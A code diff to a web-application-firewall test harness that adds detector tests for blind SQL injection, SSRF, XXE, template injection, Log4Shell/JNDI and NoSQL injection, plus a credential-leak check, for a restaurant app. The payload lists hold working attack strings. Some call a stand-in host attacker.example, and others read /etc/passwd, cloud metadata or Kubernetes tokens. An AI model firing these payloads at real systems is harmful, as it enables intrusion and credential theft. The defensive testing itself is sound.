@@ -140,6 +140,56 @@ DETECTORS = {
                     '|| uname -a', '; rm -rf /tmp/x', '; python3 -c 1'],
         'benign': ['fish & chips', 'cat food; dog food', 'salt | pepper', 'ping pong table'],
     },
+    'blind_sql_injection': {
+        'title': 'Blind SQL Injection Protection', 'rule': 'BSQLI-001',
+        'attacks': ["1 AND ASCII(SUBSTRING(version(),1,1))>52", "1; WAITFOR DELAY '0:0:5'--", "1 AND 1=2--",
+                    "1' AND IF(1=1,SLEEP(5),0)--", "1 AND SL/**/EEP(5)", "1' AND '1'='2",
+                    "1; EXEC master..xp_dirtree '\\\\attacker.example\\x'--", "1 AND UTL_HTTP.REQUEST('http://attacker.example')=1"],
+        'benign': ['Sleep well after dinner', 'mid-size pizza', 'length 30 cm', 'case of water'],
+    },
+    'ssrf': {
+        'title': 'SSRF & Cloud Metadata Protection', 'rule': 'SSRF-001',
+        'attacks': ['http://169.254.169.254/latest/meta-data/iam/security-credentials/',
+                    'http://metadata.google.internal/computeMetadata/v1/', 'http://2852039166/', 'http://0xa9fea9fe/',
+                    'http://[::ffff:169.254.169.254]/', 'gopher://127.0.0.1:6379/_FLUSHALL',
+                    'http://169.254.169.254.nip.io/', 'http://100.100.100.200/latest/meta-data/'],
+        'benign': ['https://images.unsplash.com/photo-1.jpg', 'https://chillibek.online/', '0.5', '10.5'],
+    },
+    'cloud_credentials': {
+        'title': 'Cloud Credential File Protection', 'rule': 'CLOUD-001',
+        'attacks': ['/home/ubuntu/.aws/credentials', '/root/.kube/config', '/var/run/secrets/kubernetes.io/serviceaccount/token',
+                    '/var/run/docker.sock', '~/.config/gcloud/application_default_credentials.json',
+                    'terraform.tfstate', '${env:AWS_SECRET_ACCESS_KEY}', '~/.docker/config.json'],
+        'benign': ['Kubernetes course', 'aws lambda', 'docker image of pizza', 'credentials please'],
+    },
+    'xxe': {
+        'title': 'XXE Protection', 'rule': 'XXE-001',
+        'attacks': ['<!DOCTYPE f [<!ENTITY x SYSTEM "file:///etc/passwd">]><f>&x;</f>',
+                    '<!DOCTYPE f [<!ENTITY % x SYSTEM "http://attacker.example/e.dtd"> %x;]>',
+                    '<!DOCTYPE l [<!ENTITY a "a"><!ENTITY b "&a;&a;&a;">]><l>&b;</l>',
+                    '<f xmlns:xi="http://www.w3.org/2001/XInclude"><xi:include href="file:///etc/hosts"/></f>',
+                    '<!DOCTYPE svg PUBLIC "-//W3C//DTD SVG 1.1//EN" "http://attacker.example/e.dtd">'],
+        'benign': ['<?xml version="1.0"?><order><item>Plov</item></order>', '<!DOCTYPE html>', 'XML course', 'entity'],
+    },
+    'ssti': {
+        'title': 'Template Injection Protection', 'rule': 'SSTI-001',
+        'attacks': ['{{7*7}}', '{{config.items()}}', "{{''.__class__.__mro__[1].__subclasses__()}}", '{% import os %}',
+                    '${7*7}', '<%= 7*7 %>', "${T(java.lang.Runtime).getRuntime().exec('id')}", '#set($x=1)'],
+        'benign': ['{{name}}', 'Price {total}', '50% off', 'C# {get; set;}'],
+    },
+    'jndi_injection': {
+        'title': 'Log4Shell / JNDI Protection', 'rule': 'JNDI-001',
+        'attacks': ['${jndi:ldap://attacker.example/a}', '${${lower:j}ndi:ldap://attacker.example/a}',
+                    '${${::-j}${::-n}${::-d}${::-i}:rmi://attacker.example/a}', '${jndi:dns://attacker.example/a}',
+                    '${${upper:j}ndi:ldaps://attacker.example/a}', '${j${k8s:k5:-ND}i:ldap://attacker.example/a}'],
+        'benign': ['${price}', '$5 total', 'Java course', 'JNDI tutorial'],
+    },
+    'nosql_injection': {
+        'title': 'NoSQL Injection Protection', 'rule': 'NOSQL-001',
+        'attacks': ['$ne', 'username[$ne]=admin', '{"$where": "this.password.length > 0"}', '{"$regex": "^adm"}',
+                    "';return true;var x='", '{"password": {"$gt": ""}}', 'db.users.find()'],
+        'benign': ['$5 menu', 'Price in $', 'return policy', 'this is good'],
+    },
 }
 
 
@@ -175,6 +225,9 @@ def summarize(title, key, rule, rows):
         'benign_total': len(on_ben),
         'false_positives_on': sum(blocked(r) for r in on_ben),
         'missed': sorted({f"{r['payload']} [{r['vector']}]" for r in on_att if not blocked(r)}),
+        # With this toggle OFF, an attack may still be stopped by an overlapping
+        # detector (defence in depth, e.g. SLEEP() is both SQLi and blind SQLi).
+        'caught_by_others_off': sorted({rule for r in off_att if blocked(r) for rule in r['rules']}),
         'false_positive_payloads': sorted({f"{r['payload']} [{r['vector']}]" for r in on_ben if blocked(r)}),
         'rows': rows,
     }
@@ -307,6 +360,28 @@ def run_bot(stack):
     return out
 
 
+def run_leak(stack):
+    from backend.server import get_db_connection
+    out = {'key': 'credential_leak', 'title': 'Credential Leak Prevention', 'rule': 'LEAK-001'}
+    with stack.restaurant.app_context(), get_db_connection() as connection:
+        connection.execute('INSERT INTO menu_items(category,name,description,weight,price,image_url) VALUES (?,?,?,?,?,?)',
+                           ('snacks', 'Leaky item', 'misconfigured note: AKIAIOSFODNN7EXAMPLE', '1 pc', 100, ''))
+    stack.set()
+    out['on'] = stack.request('GET', '/api/menu')
+    stack.set(credential_leak=False)
+    out['off'] = stack.request('GET', '/api/menu')
+    stack.set(mode='monitor')
+    out['monitor'] = stack.request('GET', '/api/menu')
+    with stack.restaurant.app_context(), get_db_connection() as connection:
+        connection.execute("DELETE FROM menu_items WHERE name='Leaky item'")
+    stack.set()
+    out['on_clean_menu'] = stack.request('GET', '/api/menu')
+    out['works'] = (out['on']['status'] == 502 and 'LEAK-001' in out['on']['rules'] and out['off']['status'] == 200
+                    and out['monitor']['status'] == 200 and 'LEAK-001' in out['monitor']['rules']
+                    and out['on_clean_menu']['status'] == 200)
+    return out
+
+
 def run_logging(stack):
     out = {'key': 'event_logging', 'title': 'Security Event Logging', 'rule': '-'}
     stack.set()
@@ -384,7 +459,7 @@ def main():
             for category, spec in DETECTORS.items():
                 print('…', spec['title'], flush=True)
                 results['protections'].append(run_detector(stack, category, spec))
-            for fn in (run_headers, run_rate, run_size, run_bot, run_logging, run_csp, run_modes):
+            for fn in (run_headers, run_rate, run_size, run_bot, run_leak, run_logging, run_csp, run_modes):
                 print('…', fn.__name__, flush=True)
                 results['protections'].append(fn(stack))
             print('… run_login', flush=True)
@@ -399,7 +474,8 @@ def main():
     for p in results['protections']:
         if 'attacks_total' in p:
             print(f"{p['title']:32} blocked {p['blocked_on']}/{p['attacks_total']}  OFF passed {p['passed_off']}/{p['attacks_total']}"
-                  f"  monitor logged {p['monitor_passed_and_logged']}  FP {p['false_positives_on']}/{p['benign_total']}  missed={p['missed']}")
+                  f"  monitor logged {p['monitor_passed_and_logged']}  FP {p['false_positives_on']}/{p['benign_total']}"
+                  f"  missed={p['missed']} fp={p['false_positive_payloads']} others_off={p['caught_by_others_off']}")
         else:
             print(f"{p['title']:32} works={p.get('works')}")
     print('latency', results['latency'])
